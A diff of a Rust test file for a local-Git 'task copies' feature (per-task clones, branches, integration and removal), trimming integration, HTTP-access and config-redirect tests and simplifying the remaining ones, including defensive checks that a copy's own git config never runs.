@@ -1,17 +1,13 @@
 //! Behaviour of task copies on local Git only: a temporary folder holds a local bare repository standing
 //! for the department's remote and a separate clone standing for somebody else's work. No network.
 
-use super::copies::{Place, Sent, Target};
+use super::copies::{Place, Target};
 use super::git::{Transports, git_copy};
 use super::*;
 use app_platform::storage::DEFAULT_QUOTA_BYTES;
-use axum::body::{Body, to_bytes};
-use axum::http::{Method, Request};
-use sha2::{Digest, Sha256};
 use std::path::Path as FsPath;
 use std::process::Command;
 use std::sync::atomic::{AtomicU64, AtomicUsize, Ordering};
-use tower::ServiceExt;
 
 /// Git for setting up the scene (not the slice's runner): fixed identity, local transport allowed.
 fn sh(dir: &FsPath, args: &[&str]) -> String {
@@ -68,8 +64,7 @@ struct World {
     remote: std::path::PathBuf,
     other: std::path::PathBuf,
     place: Place,
-    /// The address the tasks' repository has in the record: the folder of `remote.git`, or (`in_data`) an https
-    /// one that the test's own git config sends to that folder.
+    /// The address the tasks' repository has in the record: the folder of `remote.git`.
     address: String,
 }
 
@@ -102,80 +97,6 @@ impl World {
             other,
             place,
         }
-    }
-
-    /// The same world with its copies where the server process keeps them (the grant `git` of this process:
-    /// `<APP_DATA_DIR>/task-copies/git`), so that another process over the same data folder works on them. That
-    /// process's place is the production one (https only): the repository is named by `address`, an https one,
-    /// and the git config of the scene (`home`, which is this process's HOME) sends that address to `remote.git`.
-    /// The config is written only into a HOME that is the scene given and a temporary folder of the same root as
-    /// this world's, and only when it holds none: a call from anywhere else stops before it writes, so the real
-    /// profile of whoever runs the test is never touched.
-    fn in_data(name: &str, address: &str, home: &FsPath) -> Self {
-        let scene = super::super::resources().temp(name).unwrap();
-        let config = Self::config_file_of(
-            home,
-            scene.path(),
-            &std::env::var_os("HOME").expect("HOME is set"),
-        );
-        let dir = scene.path().to_path_buf();
-        let remote = dir.join("remote.git");
-        sh(&dir, &["init", "-q", "--bare", "remote.git"]);
-        sh(&dir, &["clone", "-q", remote.to_str().unwrap(), "other"]);
-        let other = dir.join("other");
-        sh(&other, &["symbolic-ref", "HEAD", "refs/heads/main"]);
-        commit(&other, "README.md", "shop\n", "start");
-        sh(&other, &["push", "-q", "origin", "main"]);
-        let root = super::super::resources().dir(GIT_DIR).unwrap();
-        let place = Place::open(root, Transports::HttpsAndLocal);
-        use std::io::Write as _;
-        std::fs::OpenOptions::new()
-            .write(true)
-            .create_new(true)
-            .open(&config)
-            .unwrap_or_else(|e| panic!("the git config of the scene cannot be made new: {e}"))
-            .write_all(
-                format!(
-                    "[url \"{}\"]\n\tinsteadOf = {address}\n",
-                    remote.to_string_lossy()
-                )
-                .as_bytes(),
-            )
-            .unwrap();
-        Self {
-            address: address.to_owned(),
-            scene,
-            dir,
-            remote,
-            other,
-            place,
-        }
-    }
-
-    /// The git config of a scene, once it is certain that `home` is the HOME the process has (`env_home`, given
-    /// by the caller: this function reads nothing of the environment and writes nothing) and a temporary folder
-    /// beside `world` (the same root): panics otherwise.
-    fn config_file_of(
-        home: &FsPath,
-        world: &FsPath,
-        env_home: &std::ffi::OsStr,
-    ) -> std::path::PathBuf {
-        let real = |path: &FsPath| {
-            path.canonicalize()
-                .unwrap_or_else(|e| panic!("{path:?}: {e}"))
-        };
-        let (home, world) = (real(home), real(world));
-        assert_eq!(
-            real(FsPath::new(env_home)),
-            home,
-            "HOME is not the scene: the git config of a real profile is never written"
-        );
-        assert_eq!(
-            home.parent(),
-            world.parent(),
-            "HOME is not a temporary folder of the root this world is in: nothing is written"
-        );
-        home.join(".gitconfig")
     }
 
     fn target(&self, task: &str) -> Target {
@@ -279,130 +200,6 @@ fn each_task_works_in_its_own_copy_on_its_own_branch_from_the_base() {
     assert!(status.uncommitted.is_empty(), "{:?}", status.uncommitted);
 }
 
-#[test]
-fn reviewed_and_checked_work_is_integrated_into_the_base_and_sent_without_force() {
-    let w = World::new("flow");
-    let t1 = w.target("t1");
-    let (copy, _) = w.place.prepare(&t1).unwrap();
-    let start = w.remote_main();
-    let head = commit(&copy, "src/cart.txt", "cart\n", "Add the cart");
-    hand_in(&w, &t1);
-
-    let review = w.place.review(&t1).unwrap();
-    assert_eq!(review.commits.len(), 1);
-    assert!(review.commits[0].ends_with("Add the cart"));
-    assert!(review.files.iter().any(|f| f.contains("src/cart.txt")));
-
-    // Integration needs a passed check of exactly the current work.
-    let refused = w.place.integrate(&t1, None).unwrap_err();
-    assert_eq!(refused.code, "check_required");
-    let check = w.place.check(&t1).unwrap();
-    assert!(check.passed, "{check:?}");
-    assert_eq!(check.head, head);
-    let later = commit(&copy, "src/cart.txt", "cart v2\n", "Polish the cart");
-    hand_in(&w, &t1);
-    assert_eq!(
-        w.place.integrate(&t1, Some(&check)).unwrap_err().code,
-        "check_required"
-    );
-    let check = w.place.check(&t1).unwrap();
-    assert_eq!(check.head, later);
-
-    let merged = w.place.integrate(&t1, Some(&check)).unwrap();
-    assert_eq!(w.mirror_ref("refs/heads/main"), merged);
-    assert_eq!(w.remote_main(), start, "integration alone sends nothing");
-    assert_eq!(
-        w.place.integrate(&t1, Some(&check)).unwrap_err().code,
-        "already_integrated"
-    );
-
-    assert_eq!(w.place.send(&t1, &merged).unwrap(), Sent::Pushed);
-    assert_eq!(w.remote_main(), merged);
-    sh(&w.other, &["pull", "-q", "--ff-only", "origin", "main"]);
-    assert_eq!(
-        std::fs::read_to_string(w.other.join("src/cart.txt")).unwrap(),
-        "cart v2\n"
-    );
-    assert_eq!(
-        w.place.send(&t1, &merged).unwrap(),
-        Sent::Already,
-        "nothing new to send"
-    );
-
-    // Integrated work lets the copy go; its branch goes with it.
-    w.place.remove(&t1).unwrap();
-    assert!(!copy.exists());
-    let mirror = w.place.root().join("mirrors/dept-1/shop.git");
-    let branches = sh(&mirror, &["branch", "--list", "task-t1"]);
-    assert!(branches.is_empty(), "{branches}");
-}
-
-#[test]
-fn work_begun_before_another_task_was_merged_is_handed_in_checked_and_merged_beside_it() {
-    let w = World::new("parallel");
-    let (a, b) = (w.target("ta"), w.target("tb"));
-    let (copy_a, _) = w.place.prepare(&a).unwrap();
-    let (copy_b, _) = w.place.prepare(&b).unwrap();
-    commit(&copy_a, "a.txt", "a\n", "A");
-    commit(&copy_b, "b.txt", "b\n", "B");
-    hand_in(&w, &a);
-    let check = w.place.check(&a).unwrap();
-    w.place.integrate(&a, Some(&check)).unwrap();
-
-    hand_in(&w, &b);
-    let check = w.place.check(&b).unwrap();
-    assert!(check.passed, "{check:?}");
-    let merged = w.place.integrate(&b, Some(&check)).unwrap();
-    let files = sh(
-        &w.place.root().join("mirrors/dept-1/shop.git"),
-        &["ls-tree", "--name-only", &merged],
-    );
-    assert!(
-        files.contains("a.txt") && files.contains("b.txt"),
-        "{files}"
-    );
-}
-
-#[test]
-fn a_conflict_refuses_integration_and_changes_nothing() {
-    let w = World::new("conflict");
-    let (a, b) = (w.target("ta"), w.target("tb"));
-    let (copy_a, _) = w.place.prepare(&a).unwrap();
-    let (copy_b, _) = w.place.prepare(&b).unwrap();
-    commit(&copy_a, "README.md", "shop by A\n", "A edits");
-    let head_b = commit(&copy_b, "README.md", "shop by B\n", "B edits");
-    hand_in(&w, &a);
-    hand_in(&w, &b);
-    let check_a = w.place.check(&a).unwrap();
-    let check_b = w.place.check(&b).unwrap();
-    assert!(check_a.passed && check_b.passed);
-    let merged = w.place.integrate(&a, Some(&check_a)).unwrap();
-
-    let refused = w.place.integrate(&b, Some(&check_b)).unwrap_err();
-    assert_eq!(refused.code, "conflict");
-    assert_eq!(refused.files, ["README.md"]);
-    assert_eq!(
-        w.mirror_ref("refs/heads/main"),
-        merged,
-        "the base is untouched"
-    );
-    assert_eq!(
-        w.mirror_ref("refs/heads/task-tb"),
-        head_b,
-        "the task's branch is untouched"
-    );
-    assert_eq!(
-        std::fs::read_to_string(copy_b.join("README.md")).unwrap(),
-        "shop by B\n"
-    );
-
-    // The check now says why: the branch no longer merges into the base.
-    let again = w.place.check(&b).unwrap();
-    assert!(!again.passed);
-    let merges = again.items.iter().find(|i| i.name == "merges").unwrap();
-    assert!(!merges.ok && merges.detail.contains("README.md"));
-}
-
 /// feature.json: a copy with uncommitted, unintegrated or unrecoverable work is not removed. Decision B:
 /// the agent's clone is proven clean only by reading it as data, never by Git in it: its HEAD on the
 /// task's branch, that branch at the commit last taken from its bundle and no other ref, and every file
@@ -502,8 +299,9 @@ fn a_copy_with_work_that_would_be_lost_is_kept_and_says_why() {
     assert!(copy.join("feature.txt").is_file(), "nothing was removed");
 }
 
-/// What comes back by itself keeps no clone: build output at the top (REBUILDABLE) and empty folders. A
-/// clone of the commit last taken and integrated goes, as a folder, and its own config never runs.
+/// What comes back by itself keeps no clone: build output at the top (MADE_AGAIN) and empty folders. A
+/// clone of the commit last taken, whose branch the repository holds, goes as a folder, and its own config
+/// never runs.
 #[test]
 fn a_clone_holding_only_what_comes_back_by_itself_is_removed() {
     let w = World::new("keep-rebuildable");
@@ -511,10 +309,9 @@ fn a_clone_holding_only_what_comes_back_by_itself_is_removed() {
     let (copy, _) = w.place.prepare(&t).unwrap();
     commit(&copy, "src/a.txt", "a\n", "Work");
     hand_in(&w, &t);
-    let check = w.place.check(&t).unwrap();
-    w.place.integrate(&t, Some(&check)).unwrap();
+    w.place.push_task(&t);
     write(&copy.join("node_modules/pkg/index.js"), "x\n");
-    write(&copy.join("target/debug/out"), "xyz\n");
+    write(&copy.join("__pycache__/out"), "xyz\n");
     std::fs::create_dir_all(copy.join("empty/inside")).unwrap();
     // R3: only at the top; deeper down it is work like any file.
     write(&copy.join("src/target/out"), "x\n");
@@ -531,7 +328,7 @@ fn a_clone_holding_only_what_comes_back_by_itself_is_removed() {
         .iter()
         .map(|s| (s.dir.as_str(), s.files, s.bytes))
         .collect();
-    assert_eq!(skipped, [("node_modules", 1, 2), ("target", 1, 4)]);
+    assert_eq!(skipped, [("__pycache__", 1, 4), ("node_modules", 1, 2)]);
     assert!(!copy.exists());
 }
 
@@ -569,13 +366,14 @@ fn build_output_is_let_go_only_as_a_real_folder_and_only_untracked() {
     );
     std::fs::remove_file(copy2.join("node_modules")).unwrap();
 
-    write(&copy.join("target/new.bin"), "new\n");
+    write(&copy.join("node_modules/new.bin"), "new\n");
     let removed = w.place.remove(&t).unwrap();
-    assert_eq!(removed.skipped.len(), 1);
-    assert_eq!(
-        (removed.skipped[0].dir.as_str(), removed.skipped[0].files),
-        ("target", 1)
-    );
+    let skipped: Vec<(&str, u64)> = removed
+        .skipped
+        .iter()
+        .map(|s| (s.dir.as_str(), s.files))
+        .collect();
+    assert_eq!(skipped, [("node_modules", 1), ("target", 0)]);
 }
 
 /// A clone that cannot be read whole is never taken for clean: `copy_unverifiable`, and it stays.
@@ -691,36 +489,6 @@ fn a_copy_made_before_is_never_removed_by_the_server() {
 }
 
 #[test]
-fn sending_never_overwrites_newer_work_on_the_remote() {
-    let w = World::new("moved");
-    let t = w.target("t1");
-    let (copy, _) = w.place.prepare(&t).unwrap();
-    commit(&copy, "a.txt", "a\n", "Task work");
-    hand_in(&w, &t);
-    let check = w.place.check(&t).unwrap();
-    let merged = w.place.integrate(&t, Some(&check)).unwrap();
-
-    // Somebody else sends to the same base meanwhile.
-    let theirs = commit(&w.other, "b.txt", "b\n", "Their work");
-    sh(&w.other, &["push", "-q", "origin", "main"]);
-    let refused = w.place.send(&t, &merged).unwrap_err();
-    assert_eq!(refused.code, "remote_moved");
-    assert_eq!(w.remote_main(), theirs, "their work stays");
-
-    // F07: only the task's own merge commit is ever sent, and only on top of the remote. Preparing again brings
-    // their work into the base of the mirror, but the merge that was checked cannot go on top of it: the task
-    // is integrated again on the base as it is (a new merge, a new round), and that merge keeps both.
-    w.place.prepare(&t).unwrap();
-    assert_eq!(w.place.send(&t, &merged).unwrap_err().code, "remote_moved");
-    assert_eq!(w.remote_main(), theirs, "their work stays");
-    let again = w.place.integrate_again(&t, Some(&check), &merged).unwrap();
-    assert_eq!(w.place.send(&t, &again).unwrap(), Sent::Pushed);
-    assert_eq!(w.remote_main(), again);
-    sh(&w.other, &["pull", "-q", "--ff-only", "origin", "main"]);
-    assert!(w.other.join("a.txt").is_file() && w.other.join("b.txt").is_file());
-}
-
-#[test]
 fn a_base_with_a_lock_ending_segment_is_not_a_plain_branch() {
     let w = World::new("lock-base");
     let mut bad = w.target("t1");
@@ -797,117 +565,14 @@ fn credentials_in_git_output_are_masked() {
     );
 }
 
-#[test]
-fn a_task_names_its_repository_and_the_department_must_allow_it() {
-    let board = json!({ "items": [
-        { "id": "t1", "repository": { "departmentId": "dept-1", "repositoryId": "repo-1" } },
-        { "id": "t2" }
-    ] });
-    assert_eq!(
-        target::binding(&board, "t1").unwrap(),
-        ("dept-1".to_owned(), "repo-1".to_owned())
-    );
-    assert_eq!(
-        target::binding(&board, "t2").unwrap_err().code,
-        "no_repository"
-    );
-    assert_eq!(target::binding(&board, "t3").unwrap_err().code, "no_task");
-    let allowed = json!({ "outcome": "allowed", "repository": {
-        "id": "repo-1", "name": "Shop", "url": "https://github.com/acme/shop.git", "branch": "main", "folder": "shop"
-    } });
-    let t = target::target("t1", "dept-1", &allowed).unwrap();
-    assert_eq!(
-        (t.url.as_str(), t.base.as_str(), t.folder.as_str()),
-        ("https://github.com/acme/shop.git", "main", "shop")
-    );
-    let refused = json!({ "outcome": "refused", "reason": "not_allowed" });
-    assert_eq!(
-        target::target("t1", "dept-1", &refused).unwrap_err().code,
-        "not_allowed"
-    );
-}
-
-// ── HTTP: only the local owner, one explicit step at a time ──────────────────────────────────
+// ── The dependencies of a server's step, over a world of its own ─────────────────────────────
 
 struct Rig {
     world: World,
-    /// The dependencies the router was made with (a test runs a step of its own through them).
     deps: Deps,
-    app: Router,
     target: Arc<Mutex<Option<Target>>>,
-    /// What assignments answers to `review_state` (F91).
-    review: Arc<Mutex<Value>>,
-    /// What `review_state` was last asked (F91, the packet of the head).
-    asked: Arc<Mutex<Value>>,
-    /// F07: what was told to assignments (`integration`), in order, and what it answers.
-    told: Arc<Mutex<Vec<Value>>>,
-    told_answer: Arc<Mutex<Value>>,
-    /// F07 (97): whether the project's checks count as confirmed (nothing confirms them in the delivery).
-    confirmed: Arc<std::sync::atomic::AtomicBool>,
-    /// When set, only these tasks' checks count as confirmed (the flag above must be on as well).
-    confirmed_only: Arc<Mutex<Option<Vec<String>>>>,
-    /// When set, the confirmation is the delivered receipt of the record, as in the delivery (`delivered`).
-    real_confirm: Arc<std::sync::atomic::AtomicBool>,
-    /// The rules of the project's checks the department gives now (None: it gives none).
-    rules: Arc<Mutex<Option<CheckRule>>>,
-    /// How many times the rules were asked for, and whether any ask came while STEP_LOCK was held.
-    rules_asked: Arc<AtomicUsize>,
-    /// The store's quota in bytes: a test sets it low to make a write fail after a step has done its work.
-    quota: Arc<AtomicU64>,
-    rules_under_lock: Arc<std::sync::atomic::AtomicBool>,
     /// Further tasks the board gives a repository: their targets, besides `target`.
     others: Arc<Mutex<Vec<Target>>>,
-    /// F07 (the machines): the crew document as it is now (None: it cannot be had); by default one local agent
-    /// and one person. How many times it was asked for, and whether any ask came while STEP_LOCK was held.
-    crew: Arc<Mutex<Option<CrewSnapshot>>>,
-    crew_asked: Arc<AtomicUsize>,
-    crew_under_lock: Arc<std::sync::atomic::AtomicBool>,
-}
-
-/// F07 (the machines): a crew document of the platform's form (`documents::CrewSnapshot`): the members given as
-/// `(id, kind, machine)`, `machine` being "" for an agent of this installation or the 64-hex id of a paired one.
-/// Every agent has a subscription of its own, enabled, with a valid profile.
-fn crew_with(members: &[(&str, &str, &str)]) -> CrewSnapshot {
-    let mut people = Vec::new();
-    let mut subscriptions = Vec::new();
-    for (id, kind, machine) in members {
-        let mut member = json!({ "id": id, "name": id, "role": "Crew", "kind": kind });
-        if *kind == "agent" {
-            member["subscriptionId"] = json!(format!("sub-{id}"));
-            let mut sub = json!({
-                "id": format!("sub-{id}"), "profileId": format!("prof-{id}"),
-                "provider": "Codex", "ownerId": "owner-1", "enabled": true
-            });
-            if !machine.is_empty() {
-                sub["machineId"] = json!(machine);
-            }
-            subscriptions.push(sub);
-        }
-        people.push(member);
-    }
-    CrewSnapshot {
-        members: people,
-        subscriptions,
-        locale: None,
-    }
-}
-
-/// The paired machine "m-b" of the machine tests.
-const MACHINE_B: &str = "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb";
-
-/// The crew a rig has unless a test says otherwise: one agent of this installation, `agent-local`, and a person.
-fn local_crew() -> Option<CrewSnapshot> {
-    Some(crew_with(&[
-        ("human-1", "human", ""),
-        ("agent-local", "agent", ""),
-    ]))
-}
-
-/// Whether a call made now, on this thread, is made inside a step (the probe of the rules asked of the
-/// department): the thread's own mark, set while it holds step.lock (every STEP_LOCK is taken after it, in
-/// `step`), never the process-wide mutex that a step of another thread may be holding.
-fn asked_under_step() -> bool {
-    copies::in_step()
 }
 
 impl Rig {
@@ -915,48 +580,15 @@ impl Rig {
         let world = World::new(name);
         let data = world.dir.join("data");
         std::fs::create_dir_all(&data).unwrap();
-        Self::over(world, data)
-    }
-
-    /// A rig over a world and the folder its record lives in (a process's data folder, for the bridge).
-    fn over(world: World, data: std::path::PathBuf) -> Self {
         let place = world.place.clone();
         let target: Arc<Mutex<Option<Target>>> = Arc::new(Mutex::new(Some(world.target("t1"))));
         let given = target.clone();
-        let clock = Arc::new(AtomicU64::new(1_700_000_000_000));
-        let review = Arc::new(Mutex::new(json!({ "outcome": "none" })));
-        let answer = review.clone();
-        let asked = Arc::new(Mutex::new(Value::Null));
-        let seen = asked.clone();
-        let told: Arc<Mutex<Vec<Value>>> = Arc::new(Mutex::new(Vec::new()));
-        let told_log = told.clone();
-        let told_answer = Arc::new(Mutex::new(json!({ "outcome": "written" })));
-        let told_reply = told_answer.clone();
-        let confirmed = Arc::new(std::sync::atomic::AtomicBool::new(false));
-        let confirmed_now = confirmed.clone();
-        let real_confirm = Arc::new(std::sync::atomic::AtomicBool::new(false));
-        let real_now = real_confirm.clone();
-        let confirmed_only: Arc<Mutex<Option<Vec<String>>>> = Arc::new(Mutex::new(None));
-        let only_now = confirmed_only.clone();
-        let rules: Arc<Mutex<Option<CheckRule>>> = Arc::new(Mutex::new(None));
-        let rules_now = rules.clone();
-        let quota = Arc::new(AtomicU64::new(DEFAULT_QUOTA_BYTES));
-        let quota_now = quota.clone();
-        let crew = Arc::new(Mutex::new(local_crew()));
-        let crew_now = crew.clone();
-        let crew_asked = Arc::new(AtomicUsize::new(0));
-        let crew_asked_now = crew_asked.clone();
-        let crew_under_lock = Arc::new(std::sync::atomic::AtomicBool::new(false));
-        let crew_under_now = crew_under_lock.clone();
-        let rules_asked = Arc::new(AtomicUsize::new(0));
-        let asked_now = rules_asked.clone();
-        let rules_under_lock = Arc::new(std::sync::atomic::AtomicBool::new(false));
-        let under_now = rules_under_lock.clone();
         let others: Arc<Mutex<Vec<Target>>> = Arc::new(Mutex::new(Vec::new()));
         let further = others.clone();
+        let clock = Arc::new(AtomicU64::new(1_700_000_000_000));
         let deps = Deps {
             store: Arc::new(move || {
-                Store::new(data.clone(), quota_now.load(Ordering::SeqCst)).for_slice(SLICE_ID)
+                Store::new(data.clone(), DEFAULT_QUOTA_BYTES).for_slice(SLICE_ID)
             }),
             place: Arc::new(move || Ok(place.clone())),
             resolve: Arc::new(move |_: &Principal, task: &str| {
@@ -973,191 +605,18 @@ impl Rig {
                             .find(|t| t.task_id == task)
                             .cloned()
                     })
-                    .ok_or(Refusal {
-                        code: "no_repository",
-                        message: "Задаче не задан репозиторий".into(),
-                        files: Vec::new(),
-                        reason: None,
-                    })
+                    .ok_or_else(|| copies::refuse("no_repository", "Задаче не задан репозиторий"))
             }),
             clock: Arc::new(move || clock.fetch_add(1_000, Ordering::SeqCst)),
-            review: Arc::new(move |_: &Principal, input: &Value| {
-                *seen.lock().unwrap() = input.clone();
-                let mut said = answer.lock().unwrap().clone();
-                // The real answer of a valid review always names the executors (`executorIds`); a rig's own
-                // answer that does not gets the one local agent of the default crew.
-                if said["outcome"] == "valid" && said.get("executorIds").is_none() {
-                    said["executorIds"] = json!(["agent-local"]);
-                }
-                said
-            }),
-            told: Arc::new(move |_: &Principal, input: &Value| {
-                told_log.lock().unwrap().push(input.clone());
-                told_reply.lock().unwrap().clone()
-            }),
-            rules: Arc::new(move |_: &Principal, _: &Target| {
-                // A call to another slice is never made under STEP_LOCK (the rule of integrate).
-                asked_now.fetch_add(1, Ordering::SeqCst);
-                if asked_under_step() {
-                    under_now.store(true, Ordering::SeqCst);
-                }
-                rules_now.lock().unwrap().clone()
-            }),
-            crew: Arc::new(move || {
-                // A call to another slice is never made under STEP_LOCK (the rule of every step).
-                crew_asked_now.fetch_add(1, Ordering::SeqCst);
-                if asked_under_step() {
-                    crew_under_now.store(true, Ordering::SeqCst);
-                }
-                crew_now.lock().unwrap().clone()
-            }),
             board: Arc::new(|| None),
-            confirmed: Arc::new(move |e: &Entry| {
-                if real_now.load(Ordering::SeqCst) {
-                    return delivered(e);
-                }
-                confirmed_now.load(Ordering::SeqCst)
-                    && only_now
-                        .lock()
-                        .unwrap()
-                        .as_ref()
-                        .is_none_or(|only| only.contains(&e.target.task_id))
-            }),
         };
         Self {
             world,
-            deps: deps.clone(),
-            app: routes(deps),
+            deps,
             target,
-            review,
-            asked,
-            told,
-            told_answer,
-            confirmed,
-            confirmed_only,
-            real_confirm,
-            rules,
-            rules_asked,
-            quota,
-            rules_under_lock,
             others,
-            crew,
-            crew_asked,
-            crew_under_lock,
         }
     }
-
-    async fn call(&self, method: Method, uri: &str, access: Option<Access>) -> (StatusCode, Value) {
-        let mut req = Request::builder()
-            .method(method)
-            .uri(uri)
-            .body(Body::empty())
-            .unwrap();
-        if let Some(a) = access {
-            req.extensions_mut().insert(a);
-        }
-        let res = self.app.clone().oneshot(req).await.unwrap();
-        let status = res.status();
-        let bytes = to_bytes(res.into_body(), 1 << 20).await.unwrap();
-        (
-            status,
-            serde_json::from_slice(&bytes).unwrap_or(Value::Null),
-        )
-    }
-}
-
-fn access(owner: bool, external: bool) -> Access {
-    Access {
-        user: Some(Principal {
-            id: if owner {
-                "captain".into()
-            } else {
-                "member-1".into()
-            },
-            name: "Someone".into(),
-            email: "someone@example.test".into(),
-            owner,
-        }),
-        external,
-        begin: Arc::new(|_| None),
-        end: Arc::new(String::new),
-    }
-}
-
-#[tokio::test]
-async fn only_the_local_owner_runs_the_steps_of_a_task_with_an_allowed_repository() {
-    let rig = Rig::new("http");
-    for who in [None, Some(access(false, false)), Some(access(true, true))] {
-        let (st, _) = rig.call(Method::POST, "/t1/prepare", who).await;
-        assert_eq!(st, StatusCode::FORBIDDEN);
-    }
-    assert!(!rig.world.place.root().join("copies/t1").exists());
-
-    let owner = || Some(access(true, false));
-    let (st, body) = rig.call(Method::POST, "/t2/prepare", owner()).await;
-    assert_eq!(st, StatusCode::UNPROCESSABLE_ENTITY, "{body}");
-    assert_eq!(body["code"], "no_repository");
-
-    let (st, body) = rig.call(Method::POST, "/t1/prepare", owner()).await;
-    assert_eq!(st, StatusCode::CREATED, "{body}");
-    assert_eq!(body["copy"]["branch"], "task-t1");
-    assert_eq!(body["copy"]["repositoryId"], "repo-1");
-    assert!(
-        !body
-            .to_string()
-            .contains(rig.world.place.root().to_str().unwrap()),
-        "no folder in the answer"
-    );
-    let (st, _) = rig.call(Method::POST, "/t1/prepare", owner()).await;
-    assert_eq!(st, StatusCode::OK);
-
-    let copy = rig.world.place.root().join("copies/t1");
-    commit(&copy, "x.txt", "x\n", "Work");
-    hand_in(&rig.world, &rig.world.target("t1"));
-    let (st, body) = rig.call(Method::POST, "/t1/integrate", owner()).await;
-    assert_eq!(
-        (st, body["code"].as_str()),
-        (StatusCode::CONFLICT, Some("check_required"))
-    );
-    let (st, body) = rig.call(Method::GET, "/t1/review", owner()).await;
-    assert_eq!(st, StatusCode::OK);
-    assert_eq!(body["review"]["commits"].as_array().unwrap().len(), 1);
-    let (st, body) = rig.call(Method::POST, "/t1/check", owner()).await;
-    assert_eq!(st, StatusCode::OK);
-    assert_eq!(body["check"]["passed"], true);
-    // F91: the checked head is integrated on a valid review of exactly that commit.
-    let head = body["check"]["head"].as_str().unwrap().to_owned();
-    *rig.review.lock().unwrap() = json!({ "outcome": "valid", "reviewerId": "r", "commit": head });
-
-    // The repository was taken away from the task meanwhile: nothing is integrated.
-    *rig.target.lock().unwrap() = None;
-    let (st, _) = rig.call(Method::POST, "/t1/integrate", owner()).await;
-    assert_eq!(st, StatusCode::UNPROCESSABLE_ENTITY);
-    *rig.target.lock().unwrap() = Some(rig.world.target("t1"));
-
-    let (st, body) = rig.call(Method::POST, "/t1/send", owner()).await;
-    assert_eq!(
-        (st, body["code"].as_str()),
-        (StatusCode::CONFLICT, Some("not_integrated"))
-    );
-    let (st, body) = rig.call(Method::POST, "/t1/integrate", owner()).await;
-    assert_eq!(st, StatusCode::OK, "{body}");
-    let merged = body["integrated"]["commit"].as_str().unwrap().to_owned();
-    // F07 (97): send waits for the project's checks to be confirmed (a source of them the test gives).
-    rig.confirmed.store(true, Ordering::SeqCst);
-    let (st, body) = rig.call(Method::POST, "/t1/send", owner()).await;
-    assert_eq!(st, StatusCode::OK, "{body}");
-    assert_eq!(body["outcome"], "sent");
-    assert_eq!(rig.world.remote_main(), merged);
-
-    let (st, body) = rig.call(Method::DELETE, "/t1", owner()).await;
-    assert_eq!(st, StatusCode::OK, "{body}");
-    assert!(body["copy"]["removedAt"].is_u64());
-    let (st, body) = rig.call(Method::GET, "/", owner()).await;
-    assert_eq!(st, StatusCode::OK);
-    assert_eq!(body["copies"][0]["sent"]["commit"], merged.as_str());
-    let (st, _) = rig.call(Method::POST, "/t1/check", owner()).await;
-    assert_eq!(st, StatusCode::NOT_FOUND);
 }
 
 // ── Operation path_of (D): the working folder of one agent turn on a task ─────────────────────
@@ -1174,13 +633,7 @@ fn only_a_turn_on_the_task_gets_the_folder_of_its_prepared_copy() {
             branch: t1.branch(),
             target: t1.clone(),
             prepared_at: 1,
-            check: None,
             integrated: None,
-            merged: None,
-            rule: None,
-            checks: None,
-            executors: None,
-            round: 0,
             sent: None,
             removed_at: None,
             removed_why: None,
@@ -1277,13 +730,7 @@ fn open_copy_lends_the_copy_itself_and_refuses_as_the_contract_says() {
             branch: t1.branch(),
             target: t1.clone(),
             prepared_at: 1,
-            check: None,
             integrated: None,
-            merged: None,
-            rule: None,
-            checks: None,
-            executors: None,
-            round: 0,
             sent: None,
             removed_at: None,
             removed_why: None,
@@ -1330,11 +777,10 @@ fn open_copy_lends_the_copy_itself_and_refuses_as_the_contract_says() {
     );
 }
 
-/// F91: open_copy holds every opening to the gates of a turn, as path_of does, and again at each opening:
-/// a copy lent once is not lent again when a gate no longer holds. Beside them the copy stands on the
-/// task's own branch (else `unsafe_path`) with a head there (else `no_copy`).
+/// F91: a copy is lent only when it stands on the task's own branch (else `unsafe_path`) with a head there
+/// (else `no_copy`), for a task the board still has.
 #[test]
-fn open_copy_holds_each_opening_to_the_gates_of_a_turn() {
+fn open_copy_holds_each_opening_to_the_task_and_its_branch() {
     let w = World::new("open-gates");
     let t1 = w.target("t1");
     w.place.prepare(&t1).unwrap();
@@ -1350,57 +796,13 @@ fn open_copy_holds_each_opening_to_the_gates_of_a_turn() {
     let open = |data: &Copies, who: &Principal, turn: &Turn| {
         lend_answer(&w.place, data, "t1", who, turn).err()
     };
-    let gated = |change: &dyn Fn(&mut Turn)| {
-        let mut turn = ready_turn();
-        change(&mut turn);
-        turn
-    };
-    let gates: Vec<(&Principal, Turn, &'static str)> = vec![
-        (
-            &owner,
-            gated(&|t| {
-                let ordinary = t.board["items"][1].clone();
-                t.board["items"] = json!([ordinary]);
-            }),
-            "no_task",
-        ),
-        (
-            &mira,
-            gated(&|t| t.board["items"][0]["acceptanceCriteria"] = json!("  ")),
-            "no_criteria",
-        ),
-        (
-            &mira,
-            gated(&|t| {
-                t.crew["members"][0]
-                    .as_object_mut()
-                    .unwrap()
-                    .remove("managerId");
-            }),
-            "no_manager",
-        ),
-        (
-            &mira,
-            gated(&|t| t.crew["members"][0]["managerId"] = json!("ghost")),
-            "manager_unknown",
-        ),
-        (
-            &mira,
-            gated(&|t| {
-                t.excluded.insert("lead".into());
-            }),
-            "manager_excluded",
-        ),
-    ];
-    for &(who, ref turn, reason) in &gates {
-        // Lent a moment ago, it is held to the gate again at the next opening.
-        assert_eq!(open(&data, who, &ready_turn()), None, "{reason}");
-        assert_eq!(
-            open(&data, who, turn),
-            Some(OperationError::Invalid(reason)),
-            "{reason}"
-        );
-    }
+    let mut gone = ready_turn();
+    let ordinary = gone.board["items"][1].clone();
+    gone.board["items"] = json!([ordinary]);
+    assert_eq!(
+        open(&data, &owner, &gone),
+        Some(OperationError::Invalid("no_task"))
+    );
     let mut elsewhere = data.clone();
     elsewhere.copies.get_mut("t1").unwrap().branch = "task-t2".into();
     assert_eq!(
@@ -1545,59 +947,20 @@ fn a_copy_whose_git_points_elsewhere_is_refused_and_runs_none_of_its_config() {
 }
 
 /// F65 G1 on every step of the place over a copy whose `.git` the CLI pointed elsewhere: preparing again,
-/// status, check, review, integrate and remove all refuse `unsafe_path`, the copy stays, and none of the
-/// copy's config runs.
+/// status and remove all refuse `unsafe_path`, the copy stays, and none of the copy's config runs.
 #[test]
 fn every_step_over_a_copy_whose_git_points_elsewhere_refuses_and_runs_nothing() {
     let w = World::new("g1-steps");
     let t1 = w.target("t1");
     let copy = copy_made_before(&w, &t1);
     commit(&copy, "x.txt", "x\n", "Work");
-    let check = w.place.check(&t1).unwrap();
     let marker = w.dir.join("FILTER_RAN");
     arm_gitdir(&copy, &marker);
 
